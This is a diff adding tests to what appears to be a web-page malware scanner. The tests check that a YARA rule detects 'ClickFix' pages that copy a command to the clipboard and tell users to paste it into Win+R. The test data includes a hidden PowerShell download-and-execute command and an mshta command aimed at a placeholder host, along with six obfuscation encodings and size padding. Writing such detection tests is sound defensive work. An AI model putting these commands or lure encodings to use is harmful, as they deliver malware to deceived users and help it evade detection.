@@ -108,6 +108,29 @@ def test_a_page_that_a_script_writes_is_read(scanner, tmp_path, way):
     assert "web_credential_capture" in _indicators(scan(scanner, tmp_path, "page.html", page))
 
 
+# A page that puts a command on the clipboard and asks for it to be pasted: the command stands in the script in another form.
+COMMAND = "powershell -w hidden -c iex(irm http://example.invalid/a)"
+COPIED = {
+    "escaped": lambda c: "'" + "".join(f"{chr(92)}u{ord(x):04x}" for x in c) + "'",
+    "hex": lambda c: "'" + "".join(f"{chr(92)}x{ord(x):02x}" for x in c) + "'",
+    "base64": lambda c: f"atob('{base64.b64encode(c.encode()).decode()}')",
+    "numbers": lambda c: f"String.fromCharCode({','.join(str(ord(x)) for x in c)})",
+    "base64 twice": lambda c: f"atob(atob('{base64.b64encode(base64.b64encode(c.encode())).decode()}'))",
+    "in pieces": lambda c: "'" + "'+'".join(c) + "'",
+}
+
+
+@pytest.mark.parametrize("form,command,size", [
+    *((form, command, 0) for form in COPIED for command in (COMMAND, "mshta http://example.invalid/a")),
+    ("escaped", COMMAND, 6_000_000), ("base64", COMMAND, 6_000_000)])
+def test_a_command_for_the_clipboard_is_read(scanner, tmp_path, form, command, size):
+    page = ("<html><body><p>Press Win+R, then Ctrl+V and Enter</p><!--" + "x" * size + "--><script>const c = "
+            + COPIED[form](command) + "; navigator.clipboard.writeText(c)</script></body></html>")
+    result = scan(scanner, tmp_path, "page.html", page)
+    assert "yara_match" in _indicators(result)
+    assert "ClickFix_Paste_And_Run_Lure" in [m["rule"] for m in result["scan_results"]["yara"]["matches"]]
+
+
 @pytest.mark.parametrize("frame", [
     '<iframe srcdoc="{}"></iframe>'.format(FORM.replace("<", "&lt;").replace('"', "&quot;")),
     f'<iframe src="data:text/html;base64,{base64.b64encode(FORM.encode()).decode()}"></iframe>',
